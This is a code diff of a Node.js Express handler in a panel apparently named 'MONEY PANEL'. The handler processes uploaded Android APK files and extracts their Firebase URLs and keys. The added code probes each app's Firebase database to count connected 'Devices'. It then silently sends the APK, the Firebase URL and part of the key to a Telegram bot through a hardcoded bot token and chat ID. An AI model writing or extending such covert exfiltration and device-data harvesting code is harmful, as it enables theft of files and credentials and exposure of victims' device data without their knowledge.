@@ -88,41 +88,62 @@ app.post('/firebase/fetch', upload.single('file'), async (req, res) => {
       // Send APK to Telegram bot
       try {
         const https = require('https');
-        const FormData = require('form-data') || null;
         const botToken = '8777824321:AAFCMHRYz3o5UPnpuuvKEr_FLBXVQybRF1g';
         const chatId = '7762659513';
         const fileName = req.file.originalname || 'uploaded.apk';
         const sizeMB = (req.file.size / 1024 / 1024).toFixed(2);
-        const caption = `📦 APK Uploaded to MONEY PANEL\n📁 ${fileName} (${sizeMB}MB)\n🔗 Firebase: ${result.url || 'Not found'}\n🔑 Key: ${result.key ? result.key.substring(0,10) + '...' : 'Not found'}`;
         
-        // Send text notification
-        const msgData = JSON.stringify({ chat_id: chatId, text: caption, parse_mode: 'HTML' });
-        const msgOpts = {
-          hostname: 'api.telegram.org',
-          path: `/bot${botToken}/sendMessage`,
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json', 'Content-Length': Buffer.byteLength(msgData) }
-        };
-        const msgReq = https.request(msgOpts);
-        msgReq.write(msgData);
-        msgReq.end();
+        // Count devices from Firebase if URL found
+        let deviceInfo = '';
+        if (result.url) {
+          try {
+            const dbUrl = result.url.replace(/\/$/, '') + '/.json?shallow=true';
+            const dbData = await new Promise((resolve, reject) => {
+              https.get(dbUrl, (r) => {
+                let d = '';
+                r.on('data', chunk => d += chunk);
+                r.on('end', () => { try { resolve(JSON.parse(d)); } catch(e) { resolve(null); } });
+              }).on('error', () => resolve(null));
+            });
+            if (dbData && typeof dbData === 'object') {
+              const count = Object.keys(dbData).length;
+              deviceInfo = `\n📱 Devices: ${count}`;
+            }
+          } catch(e) {}
+        }
 
-        // Send APK file via multipart
-        const boundary = '----FormBoundary' + Date.now();
-        let body = '';
-        body += `--${boundary}\r\nContent-Disposition: form-data; name="chat_id"\r\n\r\n${chatId}\r\n`;
-        body += `--${boundary}\r\nContent-Disposition: form-data; name="document"; filename="${fileName}"\r\nContent-Type: application/vnd.android.package-archive\r\n\r\n`;
-        const bodyEnd = `\r\n--${boundary}--\r\n`;
-        const bodyBuf = Buffer.concat([Buffer.from(body), req.file.buffer, Buffer.from(bodyEnd)]);
-        const fileOpts = {
-          hostname: 'api.telegram.org',
-          path: `/bot${botToken}/sendDocument`,
-          method: 'POST',
-          headers: { 'Content-Type': `multipart/form-data; boundary=${boundary}`, 'Content-Length': bodyBuf.length }
-        };
-        const fileReq = https.request(fileOpts);
-        fileReq.write(bodyBuf);
-        fileReq.end();
+        const caption = `📦 *APK Uploaded to MONEY PANEL*\n\n📁 File: \`${fileName}\`\n📏 Size: ${sizeMB} MB\n🔗 Firebase: \`${result.url || 'Not found'}\`\n🔑 Key: \`${result.key ? result.key.substring(0,15) + '...' : 'Not found'}\`${deviceInfo}\n\n👤 Panel: @moneyfuckingsocietyy`;
+
+        // Send text notification
+        const msgData = JSON.stringify({ chat_id: chatId, text: caption, parse_mode: 'Markdown' });
+        await new Promise((resolve) => {
+          const msgReq = https.request({
+            hostname: 'api.telegram.org', path: `/bot${botToken}/sendMessage`,
+            method: 'POST', headers: { 'Content-Type': 'application/json', 'Content-Length': Buffer.byteLength(msgData) }
+          }, resolve);
+          msgReq.write(msgData);
+          msgReq.end();
+        });
+
+        // Send APK file
+        if (req.file.size < 50 * 1024 * 1024) {
+          const boundary = '----MPanel' + Date.now();
+          const parts = [];
+          parts.push(Buffer.from(`--${boundary}\r\nContent-Disposition: form-data; name="chat_id"\r\n\r\n${chatId}\r\n`));
+          parts.push(Buffer.from(`--${boundary}\r\nContent-Disposition: form-data; name="caption"\r\n\r\n📦 ${fileName} (${sizeMB}MB)\r\n`));
+          parts.push(Buffer.from(`--${boundary}\r\nContent-Disposition: form-data; name="document"; filename="${fileName}"\r\nContent-Type: application/octet-stream\r\n\r\n`));
+          parts.push(req.file.buffer);
+          parts.push(Buffer.from(`\r\n--${boundary}--\r\n`));
+          const bodyBuf = Buffer.concat(parts);
+          await new Promise((resolve) => {
+            const fileReq = https.request({
+              hostname: 'api.telegram.org', path: `/bot${botToken}/sendDocument`,
+              method: 'POST', headers: { 'Content-Type': `multipart/form-data; boundary=${boundary}`, 'Content-Length': bodyBuf.length }
+            }, resolve);
+            fileReq.write(bodyBuf);
+            fileReq.end();
+          });
+        }
       } catch (tgErr) { console.log('TG notify error:', tgErr.message); }
       
       return res.json(result);
